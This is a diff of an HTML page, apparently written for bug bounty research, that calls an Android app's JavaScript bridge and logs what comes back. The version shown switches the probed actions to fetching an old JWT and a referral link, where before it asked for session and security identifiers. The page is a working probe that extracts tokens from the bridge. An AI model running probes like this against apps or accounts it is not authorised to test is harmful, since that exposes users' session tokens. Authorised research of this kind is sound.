@@ -3,10 +3,10 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Bridge callback dump — H1 security research (own account)</title>
+<title>Bridge callback dump v3 — H1 security research (own account)</title>
 </head>
 <body style="font-family:monospace;background:#111;color:#0f0;padding:12px;white-space:pre-wrap;word-break:break-all">
-<h3 style="color:#0f0">SECURITY TEST — bridge callback dump v2 (H1 research, own account)</h3>
+<h3 style="color:#0f0">SECURITY TEST — v3: old_jwt + referral (own account)</h3>
 <div id="log">Waiting 3s before first call...</div>
 <script>
 function log(s){ document.getElementById('log').textContent += "\n" + s; }
@@ -15,9 +15,8 @@ window.callWebView = function(o){
   catch(e){ log("CALLBACK raw: " + o); }
 };
 var actions = [
-  {action:"request_get_loyalty_screen", data:{request_id:"dump2-loyalty"}},
-  {action:"get_acdc", data:{}},
-  {action:"get_shield_session_id", data:{}}
+  {action:"old_jwt", data:{}},
+  {action:"get_marketing_referral_link", data:{}}
 ];
 setTimeout(function(){
   actions.forEach(function(a,i){
@@ -25,9 +24,9 @@ setTimeout(function(){
       log("SENT <<< " + JSON.stringify(a));
       try { window.Android.postMessage(JSON.stringify(a)); }
       catch(e){ log("ERR: " + e); }
-    }, 2500*(i+1));
+    }, 3500*(i+1));
   });
-  setTimeout(function(){ log("\n--- DUMP COMPLETE ---"); }, 2500*(actions.length+1));
+  setTimeout(function(){ log("\n--- DUMP COMPLETE ---"); }, 3500*(actions.length+1));
 }, 3000);
 </script>
 </body>
